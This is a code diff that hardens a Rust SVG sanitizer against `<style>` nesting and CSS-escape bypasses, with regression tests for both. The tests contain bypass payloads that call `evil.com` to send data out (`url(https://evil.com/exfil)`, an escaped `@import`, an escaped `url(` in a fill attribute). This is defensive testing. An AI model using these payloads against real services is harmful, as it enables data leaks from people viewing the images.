@@ -71,18 +71,47 @@ pub fn sanitize_svg_bytes(bytes: &[u8]) -> Result<Vec<u8>, MediaError> {
     while let Some(rel_start) = src[cursor..].find('<') {
         let start = cursor + rel_start;
 
-        if in_style_element
-            && let Some(style_start) = style_content_start.take()
-        {
-            validate_css_payload(&src[style_start..start], "<style> element")?;
-        }
-
         let end = find_xml_tag_end(src, start)?;
         let tag_body = &src[start + 1..end];
         let tag_trimmed = tag_body.trim();
 
         if tag_trimmed.is_empty() {
             return Err(MediaError::UnsafeSvg("empty XML tag `<>`".to_owned()));
+        }
+
+        if in_style_element {
+            let is_closing = tag_trimmed.starts_with('/');
+            if !is_closing {
+                return Err(MediaError::UnsafeSvg(
+                    "nested elements are forbidden inside `<style>`".to_owned(),
+                ));
+            }
+            let inner = tag_trimmed.strip_prefix('/').unwrap_or("").trim();
+            let raw_tag_name = inner
+                .split(|c: char| c.is_ascii_whitespace())
+                .next()
+                .unwrap_or("");
+            if !is_valid_xml_qname(raw_tag_name) {
+                return Err(MediaError::UnsafeSvg(format!(
+                    "invalid XML tag name `{raw_tag_name}`"
+                )));
+            }
+            let local_name = raw_tag_name
+                .rsplit_once(':')
+                .map_or(raw_tag_name, |(_, local)| local)
+                .to_ascii_lowercase();
+            let trailing = inner.get(raw_tag_name.len()..).unwrap_or("").trim();
+            if local_name != "style" || !trailing.is_empty() {
+                return Err(MediaError::UnsafeSvg(
+                    "nested elements are forbidden inside `<style>`".to_owned(),
+                ));
+            }
+            if let Some(style_start) = style_content_start.take() {
+                validate_css_payload(&src[style_start..start], "<style> element")?;
+            }
+            in_style_element = false;
+            cursor = end + 1;
+            continue;
         }
 
         if tag_trimmed.starts_with('?') {
@@ -425,10 +454,36 @@ fn validate_svg_tag_attributes(attrs: &str) -> Result<(), MediaError> {
         // Inspect inline `style` attributes and presentation attributes that accept `url(...)`.
         if attr_local == "style" {
             validate_css_payload(decoded_trimmed, "style attribute")?;
-        } else if has_external_css_url(&decoded_trimmed.to_ascii_lowercase()) {
-            return Err(MediaError::UnsafeSvg(format!(
-                "external `url(...)` reference in `{attr_name}` is forbidden"
-            )));
+        } else {
+            let is_css_presentation_attr = matches!(
+                attr_local,
+                "fill"
+                    | "stroke"
+                    | "filter"
+                    | "clip-path"
+                    | "mask"
+                    | "marker"
+                    | "marker-start"
+                    | "marker-mid"
+                    | "marker-end"
+                    | "cursor"
+                    | "color"
+                    | "stop-color"
+                    | "flood-color"
+                    | "lighting-color"
+                    | "background"
+                    | "background-image"
+            );
+            if is_css_presentation_attr && decoded_trimmed.contains('\\') {
+                return Err(MediaError::UnsafeSvg(format!(
+                    "CSS escape sequences are forbidden in `{attr_name}`"
+                )));
+            }
+            if has_external_css_url(&decoded_trimmed.to_ascii_lowercase()) {
+                return Err(MediaError::UnsafeSvg(format!(
+                    "external `url(...)` reference in `{attr_name}` is forbidden"
+                )));
+            }
         }
     }
 
@@ -642,5 +697,31 @@ fn decode_single_entity(entity: &str) -> Option<char> {
         "tab" => Some('\t'),
         "newline" => Some('\n'),
         _ => None,
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn rejects_nested_elements_inside_style_tag_bypass() {
+        let payload = br#"<svg xmlns="http://www.w3.org/2000/svg"><style><g/>rect { fill: url(https://evil.com/exfil); } @\69mport "https://evil.com/x.css";</style></svg>"#;
+        let err = sanitize_svg_bytes(payload).expect_err("nested tag inside <style> must be rejected");
+        assert!(
+            matches!(err, MediaError::UnsafeSvg(_)),
+            "expected UnsafeSvg error, got: {err:?}"
+        );
+    }
+
+    #[test]
+    fn rejects_css_backslash_escape_in_presentation_attributes() {
+        let payload = br#"<svg xmlns="http://www.w3.org/2000/svg"><rect fill="u\72l(https://evil.com/leak)" width="10" height="10"/></svg>"#;
+        let err = sanitize_svg_bytes(payload)
+            .expect_err("CSS backslash escape in fill attribute must be rejected");
+        assert!(
+            matches!(err, MediaError::UnsafeSvg(_)),
+            "expected UnsafeSvg error, got: {err:?}"
+        );
     }
 }
